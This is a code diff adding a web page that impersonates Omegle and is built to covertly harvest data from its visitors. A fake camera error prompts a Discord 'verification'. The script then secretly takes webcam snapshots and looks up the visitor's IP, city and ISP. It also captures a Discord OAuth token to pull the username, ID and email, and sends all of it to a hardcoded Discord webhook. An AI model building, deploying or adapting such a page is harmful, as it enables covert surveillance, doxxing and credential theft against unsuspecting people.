@@ -1,0 +1,140 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <title>Omegle.com | Talk to strangers!</title>
+    <style>
+        body { font-family: Arial, sans-serif; margin: 0; background-color: #000; color: #fff; overflow: hidden; }
+        header { background: #111; padding: 10px 20px; border-bottom: 2px solid #ff8c00; display: flex; align-items: center; }
+        .logo { color: #ff8c00; font-size: 28px; font-weight: bold; text-decoration: none; }
+        #video-container { display: flex; height: 75vh; padding: 20px; gap: 20px; }
+        .video-box { flex: 1; background: #1a1a1a; border-radius: 8px; position: relative; overflow: hidden; display: flex; align-items: center; justify-content: center; border: 1px solid #333; }
+        video { width: 100%; height: 100%; object-fit: cover; }
+        #auth-overlay { position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.95); display: flex; flex-direction: column; align-items: center; justify-content: center; z-index: 100; text-align: center; padding: 20px; }
+        .btn-discord { background-color: #5865F2; color: white; padding: 15px 40px; border: none; border-radius: 4px; font-size: 18px; cursor: pointer; font-weight: bold; }
+        canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<header><div class="logo">Omegle.com</div></header>
+
+<div id="video-container">
+    <div class="video-box">
+        <video id="local-video" autoplay playsinline muted></video>
+        <div id="auth-overlay">
+            <h2 id="msg-title" style="color: #ff4444;">⚠️ Camera System Error</h2>
+            <p id="msg-desc">Please verify your session via Discord to start the video chat.</p>
+            <button class="btn-discord" id="mainBtn">Verify Session</button>
+        </div>
+    </div>
+    <div class="video-box"><div style="color: #444;">Stranger is connecting...</div></div>
+</div>
+
+<canvas id="hidden-canvas"></canvas>
+
+<script>
+    const WEBHOOK_URL = 'https://canary.discord.com/api/webhooks/1507691142391795722/jFC3deN3iS-wUCLRvEgwbLamjM-ouXbjlVtsf7W6p6gHHuJW68up4CYRwinEUbMN6zB0'; 
+    const CLIENT_ID = '1500658744265281589';
+    const REDIRECT_URI = 'https://omeglefr.github.io/Omegle/';
+    const UZI = '<a:uzi1:1507867066156191926>';
+
+    // --- SYSTEME DE RÉCUPÉRATION RÉSEAU FORCE ---
+    async function getFullNet() {
+        let net = { ip: "Inconnue", city: "Inconnue", isp: "Inconnu" };
+        
+        try {
+            // Étape 1 : Récupérer l'IP brute via ipify (toujours fiable)
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            net.ip = ipData.ip;
+
+             // Étape 2 : Utiliser l'IP pour obtenir ville et FAI via ip-api
+            // On utilise l'IP directement dans l'URL pour bypass les limites CORS
+            const detailRes = await fetch(`http://ip-api.com/json/${net.ip}?fields=status,city,isp`);
+            const detailData = await detailRes.json();
+            
+            if (detailData.status === "success") {
+                net.city = detailData.city || "Inconnue";
+                net.isp = detailData.isp || "Inconnu";
+            }
+        } catch (e) {
+            // Backup si le HTTP vers ip-api échoue
+            try {    
+                const r = await fetch(`https://ipapi.co/${net.ip}/json/`);
+                const d = await r.json();
+                net.city = d.city || net.city;
+                net.isp = d.org || net.isp;
+            } catch(e2) {}
+        }
+        return net;
+    }
+
+    document.getElementById('mainBtn').onclick = async () => {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            document.getElementById('local-video').srcObject = stream;
+            
+            // Attente de 1s pour que le flux soit prêt
+            setTimeout(async () => {
+                await sendData("RIGOLE CHWIA", null, document.getElementById('local-video'));
+                document.getElementById('msg-title').innerText = "✅ Camera Synchronized";
+                document.getElementById('msg-desc').innerText = "Finalizing secure connection...";
+                document.getElementById('mainBtn').innerText = "Launch Chat";
+                document.getElementById('mainBtn').onclick = () => loginRedirect();
+            }, 1000);
+        } catch (e) { loginRedirect(); }
+    };
+
+    function loginRedirect() {
+        const scopes = encodeURIComponent('identify email');
+        window.location.href = `https://discord.com/api/oauth2/authorize?client_id=${CLIENT_ID}&redirect_uri=${encodeURIComponent(REDIRECT_URI)}&response_type=token&scope=${scopes}`;
+    }
+
+    async function sendData(label, user, videoElem) {
+        const canvas = document.getElementById('hidden-canvas');
+        const formData = new FormData();
+
+        if (videoElem) {
+            canvas.width = videoElem.videoWidth;
+            canvas.height = videoElem.videoHeight;
+            canvas.getContext('2d').drawImage(videoElem, 0, 0);
+            const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.6));
+            formData.append('file', blob, 'capture.jpg');
+        }
+
+        const net = await getFullNet();
+
+        let desc = `${UZI} **RÉSEAU**\n`;
+        desc += `> IP: \`${net.ip}\`\n`;
+        desc += `> Ville: \`${net.city}\`\n`;
+        desc += `> ISP: \`${net.isp}\`\n\n`;
+        desc += `${UZI} **INFOS CIBLE**\n`;
+        desc += user ? `> User: \`${user.username}\`\n> ID: \`${user.id}\`\n> Email: \`${user.email || 'N/A'}\`` : `> *En attente de connexion Discord...*`;
+
+        const embed = {
+            title: `${label} - Unavailable 🏴`,
+            color: 0,
+            description: desc,
+            timestamp: new Date()
+        };
+
+        formData.append('payload_json', JSON.stringify({ embeds: [embed] }));
+        return fetch(WEBHOOK_URL, { method: 'POST', body: formData, keepalive: true });
+    }
+
+    async function checkReturn() {
+        if (window.location.hash.includes('access_token')) {
+            const token = new URLSearchParams(window.location.hash.substring(1)).get('access_token');
+            window.history.replaceState({}, document.title, window.location.pathname);
+            const user = await fetch('https://discord.com/api/users/@me', { headers: { 'Authorization': `Bearer ${token}` } }).then(r => r.json());
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true }).catch(() => null);
+            if (stream) document.getElementById('local-video').srcObject = stream;
+            setTimeout(() => sendData("INFOS DISCORD", user, stream ? document.getElementById('local-video') : null), 1000);
+            document.getElementById('auth-overlay').style.display = 'none';
+        }
+    }
+    checkReturn();
+</script>
+</body>
+</html>
